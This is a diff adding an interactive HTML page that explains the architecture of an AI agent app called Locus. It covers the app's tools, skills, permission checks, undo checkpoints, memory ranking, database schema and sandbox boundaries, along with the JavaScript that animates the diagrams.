+    <p>A profile sets the tools, the step limit and how a long conversation is summarized. The loop, scheduler, runs and events are the same code. The tool list never changes during a conversation, because it sits at the front of the prompt.</p>
+    <div class="row" role="radiogroup" aria-label="Mode" id="modeSw"><button class="btn" role="radio" data-m="chat" style="color:var(--ink)">Chat</button><button class="btn" role="radio" data-m="code" style="color:var(--ink)">Code</button></div>
+  </div>
+  <div class="venn" id="venn"></div>
+  <table class="facts" id="facts"><thead><tr><th></th><th>Chat</th><th>Code</th></tr></thead><tbody></tbody></table>
+  <p class="srcs" data-src="server/agent/profiles.ts server/tools/index.ts server/code/tools.ts"></p>
+</section>
+
+<section class="wrap" id="tools">
+  <div class="intro">
+    <h2>Every tool, one at a time</h2>
+    <p>These are the 25 tools the model finds in its prompt: 7 only in chat, 10 only in code mode, 8 in both. Pick one to watch a call from start to finish. The yellow box is what the model writes, the green one what it reads back.</p>
+  </div>
+  <div class="panel tb">
+    <div id="tList"></div>
+    <div id="tShow">
+      <div class="tbhead"><h3 id="tName"></h3><span id="tMeta"></span></div>
+      <p id="tJob"></p>
+      <div class="tbstage" id="tStage"></div>
+      <div class="tbsay"><p id="tSay" aria-live="polite"></p><div class="row"><button class="btn small" id="tPrev">Back</button><button class="btn small" id="tPlay">Pause</button><button class="btn small" id="tNext">Next</button></div></div>
+      <div class="tbdots" id="tDots"></div>
+      <div class="tbio"><div><b>The model writes</b><pre id="tCall"></pre></div><div><b>The model reads</b><pre id="tRead"></pre></div></div>
+      <details><summary>What the prompt says about it</summary><pre id="tTold"></pre></details>
+    </div>
+  </div>
+  <p class="srcs" data-src="server/code/tools.ts server/code/preview-tool.ts server/code/preview.ts server/tools/web.ts server/tools/ui.ts server/tools/misc.ts server/tools/artifacts.ts server/tools/js.ts server/python/tool.ts server/connectors/tools.ts"></p>
+</section>
+
+<section class="wrap" id="skills">
+  <div class="intro">
+    <h2>Skills are read only when a task needs them</h2>
+    <p>A skill is a folder with a <code>SKILL.md</code>: written instructions for one kind of task, sometimes with scripts and reference files. It gives the model know-how, not new abilities, and never widens permissions. Locus comes with 12. All 12 work in code mode; chat offers the 7 that need no shell.</p>
+    <p>Listing them all would fill the prompt, so Locus names at most 3 that fit your message and the model loads one with the <code>Skill</code> tool. Try a message.</p>
+  </div>
+  <div class="panel">
+    <div class="row" id="kTry"></div>
+    <div class="row" style="margin-top:14px"><label for="kMsg" class="cap" style="margin:0">Your message</label><input id="kMsg" type="text" maxlength="200" autocomplete="off"><span class="row" id="kMode" role="radiogroup" aria-label="Mode"><button class="btn small" role="radio" data-m="chat">Chat</button><button class="btn small" role="radio" data-m="code">Code</button></span></div>
+    <div id="kGrid"></div>
+    <ol id="kFlow" aria-live="polite"></ol>
+  </div>
+  <div class="keys">
+    <div><h3>Where skills come from</h3><p>The project, then ones installed in Locus, the bundled 12, <code>~/.claude/skills</code>, and Claude plugins. If two share a name, the earlier source wins.</p></div>
+    <div><h3>Project skills are listed</h3><p>In code mode the first 15 from <code>.claude/skills</code>, <code>.locus/skills</code> and <code>.agents/skills</code> stand in the prompt with a short description.</p></div>
+    <div><h3>Installing asks first</h3><p>Paste a GitHub link. Locus shows the files and warnings, writes exactly what it showed after your yes, and runs none of it.</p></div>
+  </div>
+  <p class="srcs" data-src="server/skills/store.ts server/skills/tool.ts server/skills/rank.ts server/skills/github.ts server/connectors/tools.ts server/kernel.ts"></p>
+</section>
+
+<section class="wrap" id="calls">
+  <div class="intro">
+    <h2>A tool call never throws at the model</h2>
+    <p><code>runTool()</code> turns every failure into a result that says what to fix. Only a cancelled run gets past it. Pick a case and see where it leaves the pipe and what text the model reads.</p>
+  </div>
+  <div class="panel">
+    <div class="row" id="cases" role="radiogroup" aria-label="Case"></div>
+    <div class="mapbox" tabindex="0" aria-label="Stages of a tool call"><div class="pipe" id="pipe"></div></div>
+    <div id="plog" aria-live="polite"></div>
+  </div>
+  <div class="panel" style="margin-top:20px">
+    <p class="cap">Which calls run together</p>
+    <p>Neighbouring calls marked <code>parallel</code> share one <code>Promise.all</code>. Any other call runs alone, so order matters. Results always go back in call order. Add calls and see.</p>
+    <div class="row" id="gadd" style="margin-top:16px"></div>
+    <canvas id="gantt" role="img" aria-label="Timeline of the calls"></canvas>
+  </div>
+  <p class="srcs" data-src="server/tools/registry.ts server/tools/types.ts server/tools/define.ts server/agent/loop.ts server/code/session.ts server/setup/vault.ts"></p>
+</section>
+
+<section class="wrap" id="permissions">
+  <div class="intro">
+    <h2>What happens before a tool touches your project</h2>
+    <p>In code mode each file or shell call falls through the same checks in the same order, and the first one that has an opinion decides. This example project denies <code>npm publish</code>, asks before <code>npm run deploy</code> and allows <code>npm test</code>.</p>
+  </div>
+  <div class="panel gate">
+    <div>
+      <fieldset><legend>The model wants to</legend><div class="reqs" id="reqs" role="radiogroup" aria-label="Request"></div></fieldset>
+      <fieldset class="modes"><legend>Permission mode</legend><div class="row" id="pmodes" role="radiogroup" aria-label="Permission mode"></div></fieldset>
+    </div>
+    <div><ol id="gates"></ol><div id="verdict" aria-live="polite"></div></div>
+  </div>
+  <div class="keys">
+    <div><h3>Saved credentials always ask</h3><p>A call that uses one needs your yes in every mode, bypass included.</p></div>
+    <div><h3>Edits can be undone</h3><p>A private git repository per project records the files before and after each turn, so command side effects are covered too.</p></div>
+    <div><h3>Edits are checked</h3><p>New type errors go straight back to the model. When it stops, your project check runs, for at most 3 failed rounds.</p></div>
+  </div>
+  <p class="srcs" data-src="server/code/permissions.ts server/code/bash-parse.ts server/code/session.ts"></p>
+</section>
+
+<section class="wrap" id="undo">
+  <div class="intro">
+    <h2>Undo compares three git trees</h2>
+    <p>Before the first change of a turn, <code>begin()</code> writes a tree of the whole project into Locus's own git folder. <code>mark()</code> writes another after it. Your project's <code>.git</code> is never used, and ignored files are not covered.</p>
+  </div>
+  <div class="panel">
+    <div class="row"><button class="btn" id="uTurn">1. Run a turn</button><button class="btn" id="uYou">2. Edit b.ts yourself</button><button class="btn" id="uUndo">3. Undo the turn</button><button class="btn" id="uReset">Start over</button></div>
+    <div class="mapbox" tabindex="0" aria-label="Project trees"><div class="trees" id="trees"></div></div>
+    <p id="utext" aria-live="polite" style="min-height:3.2em"></p>
+  </div>
+  <p class="srcs" data-src="server/code/checkpoints.ts server/code/session.ts"></p>
+</section>
+
+<section class="wrap" id="memory">
+  <div class="intro"><h2>Memory keeps facts and exact words</h2></div>
+  <div class="two">
+    <div><h3>Facts about you</h3><p>When you say something about yourself, the model pulls out short facts after its reply. A new fact that replaces an old one marks it as no longer valid, so the history stays. Up to 5 matching facts join a message.</p></div>
+    <div><h3>Past conversations</h3><p>Each question and answer is filed word for word with its date. Up to 2 passages join a message, and only when they clearly match. Private chats are never filed.</p></div>
+  </div>
+  <div class="panel">
+    <h3>How facts are ranked for “how should I deploy the Atlas API?”</h3>
+    <p style="margin:6px 0 14px">Four rankings vote, and a higher place counts more. A fact must match by words or names to take part. The facts are examples; the weights are the real ones.</p>
+    <div class="mapbox" tabindex="0" aria-label="Ranking diagram"><svg id="fuse" viewBox="0 0 1100 330" role="img" aria-label="Four example facts moving through four rankings into one result"></svg></div>
+  </div>
+  <p class="srcs" data-src="server/memory/store.ts server/memory/history.ts server/agent/reflect.ts"></p>
+</section>
+
+<section class="wrap" id="messages">
+  <div class="intro">
+    <h2>A conversation is a tree</h2>
+    <p>Each message row has a <code>parent_id</code>, and <code>conversations.leaf_id</code> marks where you are. Editing or regenerating adds a sibling and deletes nothing. The prompt is the path from the root to the leaf. Select any message to switch to its branch.</p>
+  </div>
+  <div class="panel">
+    <div class="row"><button class="btn" id="tSend">Send a message</button><button class="btn" id="tRegen">Regenerate the answer</button><button class="btn" id="tEdit">Edit the last question</button><button class="btn" id="tReset">Start over</button></div>
+    <div class="mapbox" tabindex="0" aria-label="Message tree"><svg id="mtree" viewBox="0 0 1100 330"></svg></div>
+    <pre id="mpath" aria-live="polite"></pre>
+  </div>
+  <p class="srcs" data-src="server/store/conversations.ts server/kernel.ts"></p>
+</section>
+
+<section class="wrap" id="schema">
+  <div class="intro">
+    <h2>The database</h2>
+    <p>One SQLite file in WAL mode through <code>node:sqlite</code>, with FTS5 for search. Select a table to see its columns and links. Yellow links are foreign keys; dashed lilac ones are plain ids that the code follows.</p>
+  </div>
+  <div class="panel db">
+    <div id="tables"></div>
+    <div><h3 id="tname"></h3><p id="twhat" style="margin-top:6px"></p><table id="cols"></table></div>
+  </div>
+  <p class="srcs" data-src="server/db.ts"></p>
+</section>
+
+<section class="wrap" id="walls">
+  <div class="intro"><h2>Where the walls are</h2></div>
+  <dl class="walls">
+    <div><dt>The API</dt><dd>Listens on 127.0.0.1 only and refuses any page that is not Locus itself, because this API can run commands.</dd></div>
+    <div><dt>Generated apps</dt><dd>Run in a sandboxed frame with no access to Locus. Every call across the bridge is checked.</dd></div>
+    <div><dt>Python</dt><dd>Runs as WebAssembly inside a hidden browser page, limited to 768 MB and 90 seconds a call.</dd></div>
+    <div><dt>Web pages</dt><dd>Only addresses you wrote or a tool returned can be opened, never private network ones. The text is marked untrusted.</dd></div>
+    <div><dt>Secrets</dt><dd>Swapped for references before a message is stored, encrypted on disk, and removed from every tool result.</dd></div>
+    <div><dt>Shell commands</dt><dd>No wall yet. A command you approve can do anything you can; a real sandbox is planned with the Rust shell.</dd></div>
+  </dl>
+  <p class="srcs" data-src="server/http.ts server/python/sandbox.ts server/tools/net.ts server/setup/vault.ts"></p>
+</section>
+
+<section class="wrap" id="reference">
+  <div class="intro"><h2>Working on it</h2></div>
+  <div class="ref">
+    <div><h3>Add a tool</h3><ol>
+      <li>Write it with <code>defineTool()</code>: name, description, zod schema, <code>run(args, ctx)</code>.</li>
+      <li>Set <code>parallel</code> only if it changes nothing. Use <code>shown</code> to hide rare parameters from the prompt.</li>
+      <li>Return <code>content</code> for the model and <code>view</code> for the card. Throw an <code>Error</code> with a useful message to fail.</li>
+      <li>Add it to <code>CHAT_TOOLS</code> or <code>CODE_TOOLS</code>. This changes the cached prefix of every conversation.</li>
+      <li>If it touches files or runs commands, teach <code>CodeSession.before()</code> about it, or it runs unasked.</li>
+      <li>Run <code>npm test</code>. <code>test/tokens.test.ts</code> fails if the prompt outgrew its budget.</li>
+      <li>Run <code>npm run bench</code> on the real model before and after. The mock always makes the right call.</li>
+    </ol></div>
+    <div><h3>Commands</h3><table>
+      <tr><td><code>npm run dev</code></td><td>Server with reload, and Vite</td></tr>
+      <tr><td><code>npm run dev:mock</code></td><td>Scripted model server on port 8095, no GPU needed</td></tr>
+      <tr><td><code>npm test</code></td><td>Vitest</td></tr>
+      <tr><td><code>npm run typecheck</code></td><td>TypeScript over the whole project</td></tr>
+      <tr><td><code>npm run bench</code></td><td>20 tasks on the real model</td></tr>
+      <tr><td><code>npm run build</code></td><td>UI and bundled server into <code>dist/</code></td></tr>
+      <tr><td><code>npm run package</code></td><td>Build, then the setup zip</td></tr>
+    </table></div>
+    <div><h3>Main endpoints</h3><table>
+      <tr><td><code>POST /api/chat</code></td><td>Starts a run and returns its ids. 409 if the chat or project is busy</td></tr>
+      <tr><td><code>GET /api/runs/:id/events</code></td><td>SSE, resumes from <code>Last-Event-ID</code> or <code>?after=</code></td></tr>
+      <tr><td><code>POST /api/runs/:id/respond</code></td><td>Answers a question or an approval</td></tr>
+      <tr><td><code>POST /api/runs/:id/steer</code></td><td>Adds a message to a working run</td></tr>
+      <tr><td><code>POST /api/runs/:id/cancel</code></td><td>Aborts the run</td></tr>
+      <tr><td><code>POST /api/conversations/:id/compact</code></td><td>Summarizes now. <code>DELETE</code> undoes it</td></tr>
+      <tr><td><code>POST /api/messages/:id/undo</code></td><td>Restores the files a turn changed</td></tr>
+      <tr><td><code>GET /api/status</code></td><td>Model, slot, queue and recent runs</td></tr>
+    </table></div>
+    <div><h3>Environment</h3><table>
+      <tr><td><code>LOCUS_PORT</code></td><td>7420</td></tr>
+      <tr><td><code>LOCUS_DATA</code></td><td><code>data/</code>. Point it at a scratch folder for tests</td></tr>
+      <tr><td><code>LOCUS_LLM_URL</code></td><td><code>http://127.0.0.1:8080/v1</code></td></tr>
+      <tr><td><code>LOCUS_LLM_MODEL</code></td><td>First model the server lists</td></tr>
+      <tr><td><code>LOCUS_LLM_KEY</code></td><td>Empty. Keep it out of files</td></tr>
+      <tr><td><code>LOCUS_LLM_DIALECT</code></td><td><code>auto</code>, <code>qwen4-strata</code>, <code>qwen-template</code> or <code>openai</code></td></tr>
+      <tr><td><code>LOCUS_CONTEXT</code></td><td>Window size, for servers that do not report it</td></tr>
+      <tr><td><code>LOCUS_SEARXNG_URL</code></td><td>Empty, which means DuckDuckGo</td></tr>
+    </table></div>
+  </div>
+</section>
+
+<section class="wrap" id="source">
+  <div class="intro"><h2>Where the code lives</h2><p>Area is lines of code. Select a block to see what it does.</p></div>
+  <div id="tree"></div>
+  <div id="treeinfo" aria-live="polite"></div>
+</section>
+</main>
+<footer class="wrap">Drawn from the source and <code>docs/ARCHITECTURE.md</code> on 28 December 2026. Journeys, conversation sizes and example facts are illustrations; limits, weights and order of checks come from the code.</footer>
+
+<script>
+const $ = (s, r = document) => r.querySelector(s), $$ = (s, r = document) => [...r.querySelectorAll(s)];
+const css = (n) => getComputedStyle(document.documentElement).getPropertyValue(n).trim();
+const C = Object.fromEntries(["petrol","petrol-2","petrol-3","kept","now","you","back","pale","ink"].map((k) => [k, css("--" + k)]));
+const still = matchMedia("(prefers-reduced-motion: reduce)").matches;
+const DISPLAY = css("--display");
+
+/** Calls draw(seconds) each frame, only while the element is on screen. */
+function animate(el, draw) {
+  let on = false, last = 0;
+  const frame = (t) => { if (!on) return; draw(Math.min(.05, (t - last) / 1000)); last = t; requestAnimationFrame(frame); };
+  new IntersectionObserver(([e]) => { const was = on; on = e.isIntersecting; if (on && !was) { last = performance.now(); requestAnimationFrame(frame); } }).observe(el);
+}
+function fit(cv) {
+  const g = cv.getContext("2d"), size = { w: 0, h: 0 };
+  const set = () => { const d = devicePixelRatio || 1; size.w = cv.clientWidth; size.h = cv.clientHeight; cv.width = size.w * d; cv.height = size.h * d; g.setTransform(d, 0, 0, d, 0, 0); size.changed?.(); };
+  new ResizeObserver(set).observe(cv); set();
+  return [g, size];
+}
+
+/* ---------- hero: the tape ---------- */
+{
+  const cv = $("#deck"), [g, size] = fit(cv);
+  const K = 0, N = 1, W = 2;
+  const turn = (q, a, held) => [...held.map((t) => [t, K]), ...q.map((t) => [t, N]), ...a.map((t) => [t, W])];
+  const front = ["effort: low", "web_search", "web_fetch", "run_js", "python", "render_ui", "ask_user", "You are Locus"];
+  const q1 = ["time: Mon 28 Dec", "why is", "the sky", "blue?"], a1 = ["Air", "scatters", "blue light", "more than", "red."];
+  const q2 = ["time: Mon 28 Dec", "and at", "sunset?"], a2 = ["The light", "crosses", "more air,", "so the blue", "is gone."];
+  const cells = [...turn(q1, a1, front), ...turn(q2, a2, [...front, ...q1, ...a1])];
+  g.font = `600 17px ${DISPLAY}`;
+  let total = 0;
+  const strip = cells.map(([t, k]) => { const w = g.measureText(t).width + 26, c = { t, k, x: total, w }; total += w; return c; });
+  let at = 250, kind = -1;
+  const speed = [620, 190, 62], fill = [C.kept, C.now, "#ffffff"], lamps = $$("#speeds span");
+  const reel = (x, y, r, turnBy) => {
+    g.save(); g.translate(x, y);
+    g.fillStyle = C["petrol-3"]; g.beginPath(); g.arc(0, 0, r, 0, 7); g.fill();
+    g.strokeStyle = C["petrol-2"]; g.lineWidth = 1.5;
+    for (let i = r * .5; i < r; i += 7) { g.beginPath(); g.arc(0, 0, i, 0, 7); g.stroke(); }
+    g.rotate(turnBy);
+    g.fillStyle = C.pale; g.beginPath(); g.arc(0, 0, r * .46, 0, 7); g.fill();
+    g.fillStyle = C.petrol;
+    for (let i = 0; i < 3; i++) { g.rotate(Math.PI * 2 / 3); g.beginPath(); g.arc(0, -r * .27, r * .115, 0, 7); g.fill(); }
+    g.beginPath(); g.arc(0, 0, r * .07, 0, 7); g.fill();
+    g.restore();
+  };
+  const draw = (dt) => {
+    const { w, h } = size, mid = w / 2, y = h * .64, th = 54, r = Math.min(h * .33, w * .17);
+    const under = strip.find((c) => at >= c.x && at < c.x + c.w) ?? strip[0];
+    if (!still) at = (at + speed[under.k] * dt) % total;
+    if (under.k !== kind) { kind = under.k; lamps.forEach((l, i) => l.classList.toggle("on", i === kind)); }
+    g.clearRect(0, 0, w, h);
+    const lx = r * .9 + w * .03, rx = w - lx, ry = y - r * .82;
+    reel(lx, ry, r, at / 90); reel(rx, ry, r, at / 90);
+    g.fillStyle = C["petrol-2"]; g.fillRect(0, y - 5, w, th + 10);
+    g.font = `600 17px ${DISPLAY}`; g.textBaseline = "middle";
+    for (let rep = -2; rep <= 2; rep++) for (const c of strip) {
+      const x = mid + c.x + rep * total - at;
+      if (x > w || x + c.w < 0) continue;
+      // Text to the right of the head has not been reached: written words do not exist yet.
+      const ahead = x > mid, coming = c.k === W && ahead;
+      g.globalAlpha = coming ? .16 : ahead ? .55 : 1;
+      g.fillStyle = fill[c.k]; g.fillRect(x + 1.5, y, c.w - 3, th);
+      if (!coming) { g.globalAlpha = ahead ? .8 : 1; g.fillStyle = C.ink; g.fillText(c.t, x + 13, y + th / 2 + 1); }
+    }
+    g.globalAlpha = 1;
+    g.fillStyle = fill[kind];
+    g.beginPath(); g.moveTo(mid - 46, y - 74); g.lineTo(mid + 46, y - 74); g.lineTo(mid + 46, y - 38); g.lineTo(mid + 3, y - 4); g.lineTo(mid - 3, y - 4); g.lineTo(mid - 46, y - 38); g.fill();
+    g.fillRect(mid - 2, y - 6, 4, th + 14);
+    g.fillStyle = C.ink; g.textAlign = "center"; g.fillText("the slot", mid, y - 54); g.textAlign = "left";
+  };
+  size.changed = () => draw(0);
+  draw(0); if (!still) animate(cv, draw);
+}
+
+/* ---------- system map ---------- */
+{
+  const svg = $("#map");
+  const box = (id, x, y, w, h, t, s) => `<g class="node" data-n="${id}"><rect class="body" x="${x}" y="${y}" width="${w}" height="${h}" rx="5"/><text class="t" x="${x + 14}" y="${y + 30}">${t}</text><text class="s" x="${x + 14}" y="${y + 52}">${s}</text></g>`;
+  const EDGES = {
+    ui: "M200 250H245", hr: "M355 250H400", rl: "M540 250H585", lc: "M655 215V160", mc: "M540 125H585", ls: "M725 250H770", fs: "M832 160V215",
+    sm: "M895 250H960", lg: "M655 285V340", gt: "M725 375H770", to: "M895 375H928V480H960", rv: "M470 285V340", rd: "M400 270H382V470", md: "M400 125H368V470",
+  };
+  const chips = (list, x, y, w, gap, cols) => list.map((t, i) => { const cx = x + (i % cols) * (w + gap), cy = y + Math.floor(i / cols) * 32; return `<rect class="chip" x="${cx}" y="${cy}" width="${w}" height="25" rx="3"/><text class="chiptext" x="${cx + 9}" y="${cy + 17}">${t}</text>`; }).join("");
+  const reel = (x) => `<g class="mreel" transform="translate(${x} 178)"><circle r="37" fill="${C["petrol-3"]}"/><g class="spin"><circle r="18" fill="${C.pale}"/>${[0, 120, 240].map((a) => `<circle r="4.5" cy="-10" transform="rotate(${a})" fill="${C.petrol}"/>`).join("")}</g></g>`;
+  svg.innerHTML = `
+    <rect class="frame" x="226" y="40" width="686" height="535" rx="8"/><text class="lab" x="242" y="66">One Node process on 127.0.0.1:7420</text>
+    ${Object.entries(EDGES).map(([k, d]) => `<path class="edge" data-e="${k}" d="${d}"/>`).join("")}
+    ${box("ui", 30, 205, 170, 90, "Browser", "React, draws events")}
+    ${box("http", 245, 205, 110, 90, "HTTP API", "own page only")}
+    ${box("memory", 400, 90, 140, 70, "Memory", "facts, past talk")}
+    ${box("context", 585, 90, 140, 70, "Context", "builds the prompt")}
+    ${box("reflect", 770, 90, 125, 70, "Reflector", "after the turn")}
+    ${box("run", 400, 215, 140, 70, "Run", "keeps every event")}
+    ${box("loop", 585, 215, 140, 70, "Agent loop", "step, tools, repeat")}
+    ${box("sched", 770, 215, 125, 70, "Scheduler", "who goes next")}
+    ${box("vault", 400, 340, 140, 70, "Vault", "hides secrets")}
+    ${box("gate", 585, 340, 140, 70, "Permissions", "allow, ask, deny")}
+    ${box("tools", 770, 340, 125, 70, "Tools", "15 chat, 18 code")}
+    <g class="node" data-n="db"><rect class="body" x="245" y="470" width="650" height="88" rx="5"/><text class="t" x="259" y="500">SQLite</text><text class="s" x="322" y="500">data/locus.db</text>${chips(["conversations", "messages", "memories", "exchanges", "artifacts", "blobs"], 259, 518, 98, 6, 6)}</g>
+    <g class="node" data-n="slot"><rect class="body" x="960" y="90" width="215" height="250" rx="5"/><text class="t" x="974" y="120">Model slot</text>${reel(1015)}${reel(1120)}
+      <rect x="974" y="228" width="187" height="22" fill="${C.petrol}"/><rect id="mk" x="974" y="228" width="0" height="22" fill="${C.kept}"/><rect id="mn" x="974" y="228" width="0" height="22" fill="#fff"/>
+      <text class="s" id="mstate" x="974" y="280">Idle</text><text class="s" x="974" y="318">Qwen4 on Strata, port 8080</text></g>
+    <g class="node" data-n="world"><rect class="body" x="960" y="400" width="215" height="172" rx="5"/><text class="t" x="974" y="430">What tools reach</text>${chips(["Project files, shell", "Web pages", "Python sandbox", "Connected apps"], 974, 440, 187, 0, 1)}</g>
+    <circle id="packet" r="11"/>`;
+
+  // route: edges to travel ("-x" = backwards), at: where the step happens, slot: [kept share, written share, words]
+  const T = {
+    chat: { name: "Ask a question in chat", steps: [
+      [[], "ui", "You press send", "The browser posts your text and gets back a run id. It then listens to that run's events.", "POST /api/chat"],
+      [["ui"], "http", "The API checks who is calling", "Only Locus's own page on this computer may call it. Another website, or a dev server the agent started, gets a 403.", "http.ts"],
+      [["hr", "rv"], "vault", "Secrets are taken out", "A key or password in your message is swapped for a reference before anything is stored.", "setup/vault.ts"],
+      [["-rv", "rl", "lc", "-mc"], "memory", "Memory adds what fits", "Up to 5 facts and 2 passages from past conversations are put into this message, not into the instructions.", "memory/store.ts, memory/history.ts"],
+      [["md"], "db", "The message is stored as the model will read it", "Date and recalled facts included, so later prompts repeat it letter for letter and the cache still matches.", "kernel.ts, startChat"],
+      [["-rd"], "run", "A run starts on the server", "It numbers and keeps every event. If you reload the page, it replays from the last one you saw.", "agent/runs.ts"],
+      [["rl", "lc"], "context", "The prompt is put together", "Fixed instructions first, then the conversation, then the new message. Nothing earlier is rewritten.", "agent/context.ts, assemble"],
+      [["-lc", "ls"], "sched", "The scheduler hands over the slot", "Your message is interactive work. If a background job is running, it is stopped.", "llm/scheduler.ts"],
+      [["sm"], "slot", "The model reads the new part and answers", "Everything it already holds is skipped. Thinking, text and tool calls stream out as they are written.", "llm/provider.ts", [.82, .16, "Writing the answer"]],
+      [["-sm", "-ls", "-rl", "-hr", "-ui"], "ui", "The answer appears as it is written", "Browser and server build the message with the same reducer, so what you see is what gets saved.", "shared/reducer.ts"],
+      [["ui", "hr", "rd"], "db", "The finished turn is saved", "The exact prompt text, what you saw, and token counts go to the database. The exchange is filed for later recall.", "agent/loop.ts, persist"],
+    ]},
+    code: { name: "Fix a bug in code mode", steps: [
+      [["ls", "sm"], "slot", "The model asks for two reads", "It calls Read and Grep in the same step instead of answering.", "agent/loop.ts, streamStep", [.8, .08, "Writing tool calls"]],
+      [["-sm", "-ls", "lg"], "gate", "Both calls are read-only, so they pass", "Rules are looked up again for each call, so a mode you switch during the run applies at once.", "code/permissions.ts, decide"],
+      [["gt", "to"], "world", "Reads run side by side", "Tools marked safe to run in parallel do. Everything else runs alone and in order.", "agent/loop.ts, executeTools"],
+      [["-to", "-gt", "-lg"], "loop", "Results join the end of the prompt", "Text over 6,000 characters goes to the database. The model gets its start and end, and can page through the rest.", "tools/registry.ts, offload"],
+      [["ls", "sm"], "slot", "The model writes an edit", "Only the results are read. An edit is an exact old and new text, which costs far fewer words than a whole file.", "code/tools.ts, Edit", [.86, .1, "Writing an edit"]],
+      [["-sm", "-ls", "lg"], "gate", "The edit is allowed in this mode", "Files are recorded first in a private git repository, so you can undo the whole turn.", "code/checkpoints.ts"],
+      [["gt", "to"], "world", "The file changes and is checked", "A language server compares errors before and after. Only the new ones are reported to the model.", "code/diagnostics.ts"],
+      [["-to", "-gt", "-lg", "ls", "sm"], "slot", "The model says it is done", "It answers without calling a tool. In code mode that does not end the run yet.", "agent/loop.ts", [.92, .05, "Writing the answer"]],
+      [["-sm", "-ls"], "loop", "Locus checks the work", "Leftover type errors, pages nobody looked at and your project check can each send it back to work.", "code/session.ts, beforeStop"],
+      [["-rl", "-hr", "-ui"], "ui", "You see the answer and the changed files", "The run ends after at most 120 steps. A model that makes the same call 6 times is stopped earlier.", "agent/loop.ts, LoopGuard"],
+    ]},
+    idle: { name: "After the answer", bg: true, steps: [
+      [[], "reflect", "The reflector looks at the finished turn", "Does the chat need a name? Did you say something about yourself? If neither, it does nothing.", "agent/reflect.ts, afterTurn"],
+      [["fs"], "sched", "The job waits for a quiet moment", "It starts only when no run is active and you have not typed for 4 seconds.", "llm/scheduler.ts, pump"],
+      [["sm"], "slot", "One extra question on the same conversation", "The model still holds the whole chat, so only the short instruction is new. It returns a title and facts together.", "agent/reflect.ts, sideQuery", [.93, .05, "Background work"]],
+      [["-sm", "-fs"], "reflect", "The answer is checked", "It must match a schema. Only facts the model was shown can be marked as replaced.", "agent/reflect.ts, parseReflection"],
+      [["fs", "-ls", "lc", "-mc"], "memory", "New facts are saved", "Near duplicates are skipped. They reach later messages through recall, and new chats through the profile.", "memory/store.ts, add"],
+      [["md"], "db", "Existing chats keep their instructions", "Each chat froze its profile when it began. Changing that would make the model read all of it again.", "kernel.ts, system_snapshot"],
+    ]},
+  };
+  let trip = "chat", step = 0, playing = false, job = 0, timer = 0;
+  const packet = $("#packet"), wait = (ms) => new Promise((r) => (timer = setTimeout(r, ms)));
+
+  $("#trips").innerHTML = Object.entries(T).map(([k, t]) => `<button class="btn" role="radio" data-t="${k}">${t.name}</button>`).join("");
+  const travel = async (edges, mine) => {
+    for (const e of edges) {
+      const back = e[0] === "-", p = $(`[data-e="${back ? e.slice(1) : e}"]`), len = p.getTotalLength(), ms = Math.max(170, len * 3);
+      p.classList.add("on");
+      if (still) continue;
+      packet.style.opacity = 1;
+      await new Promise((done) => {
+        const t0 = performance.now();
+        const f = (t) => {
+          if (mine !== job) return done();
+          const u = Math.min(1, Math.max(0, (t - t0) / ms)), s = u * u * (3 - 2 * u), pt = p.getPointAtLength(len * (back ? 1 - s : s));
+          packet.setAttribute("cx", pt.x); packet.setAttribute("cy", pt.y);
+          u < 1 ? requestAnimationFrame(f) : done();
+        };
+        requestAnimationFrame(f);
+      });
+      if (mine !== job) return;
+    }
+    packet.style.opacity = 0;
+  };
+  const slot = (s, mine) => {
+    const mk = $("#mk"), mn = $("#mn"), W = 187;
+    $("#mstate").textContent = s ? s[2] : "Idle";
+    mk.setAttribute("width", s ? W * s[0] : 0); mn.setAttribute("x", 974 + (s ? W * s[0] : 0)); mn.setAttribute("width", 0);
+    if (!s) return;
+    if (still) return mn.setAttribute("width", W * s[1]);
+    const t0 = performance.now(), spins = $$(".mreel .spin");
+    const f = (t) => {
+      if (mine !== job) return;
+      const u = Math.min(1, Math.max(0, (t - t0) / 3000));
+      mn.setAttribute("width", W * s[1] * u); spins.forEach((x) => x.setAttribute("transform", `rotate(${u * 300})`));
+      if (u < 1) requestAnimationFrame(f);
+    };
+    requestAnimationFrame(f);
+  };
+  async function show(n, move = true) {
+    const mine = ++job; clearTimeout(timer);
+    step = n;
+    const t = T[trip], [route, at, title, text, src, s] = t.steps[n];
+    svg.classList.toggle("bg", !!t.bg);
+    $$("#trips button").forEach((b) => b.setAttribute("aria-checked", b.dataset.t === trip));
+    $("#ticks").innerHTML = t.steps.map((x, i) => `<button class="${i < n ? "done" : i === n ? "now" : ""}" aria-label="Step ${i + 1}: ${x[2]}" title="${x[2]}"></button>`).join("");
+    $("#tell").innerHTML = `<h3>${title}</h3><p>${text}</p><p class="src"><code>${src}</code></p>`;
+    $("#prev").disabled = n === 0; $("#next").disabled = n === t.steps.length - 1;
+    $("#play").textContent = playing ? "Pause" : n === t.steps.length - 1 ? "Play again" : "Play";
+    $$(".node.on, .edge.on", svg).forEach((x) => x.classList.remove("on"));
+    slot(null); packet.style.opacity = 0;
+    if (move) await travel(route, mine);
+    if (mine !== job) return;
+    $(`[data-n="${at}"]`, svg).classList.add("on");
+    slot(s, mine);
+    if (!playing) return;
+    await wait(1400 + text.length * 32);
+    if (mine !== job || !playing) return;
+    if (n + 1 < t.steps.length) show(n + 1); else { playing = false; $("#play").textContent = "Play again"; }
+  }
+  $("#trips").onclick = (e) => { const k = e.target.dataset.t; if (k) { trip = k; playing = !still; show(0); } };
+  $("#ticks").onclick = (e) => { const i = [...$("#ticks").children].indexOf(e.target); if (i >= 0) { playing = false; show(i); } };
+  $("#prev").onclick = () => { playing = false; show(Math.max(0, step - 1)); };
+  $("#next").onclick = () => { playing = false; show(Math.min(T[trip].steps.length - 1, step + 1)); };
+  $("#play").onclick = () => { playing = !playing; show(playing && step === T[trip].steps.length - 1 ? 0 : step, playing); };
+  show(0, false);
+  const seen = new IntersectionObserver(([e]) => { if (e.isIntersecting) { seen.disconnect(); if (!still && job === 1) { playing = true; show(0); } } }, { threshold: .5 });
+  seen.observe(svg);
+}
+
+/* ---------- prompt cost ---------- */
+{
+  const WIN = 65536, TPS = 850, tape = $("#tape");
+  let hist = 21000, sum = 0, tail = 600, token = 0, busy = null;
+  const names = { fixed: "", sum: "Summary", hist: "Conversation", tail: "New" };
+  tape.innerHTML = Object.keys(names).map((k) => `<div class="seg" data-s="${k}"><i></i><b>${names[k]}</b></div>`).join("") + [60, 70, 80].map((p) => `<div class="mark" style="left:${p}%">${p}%</div>`).join("");
+  const sizes = () => ({ fixed: 2044, sum, hist, tail });
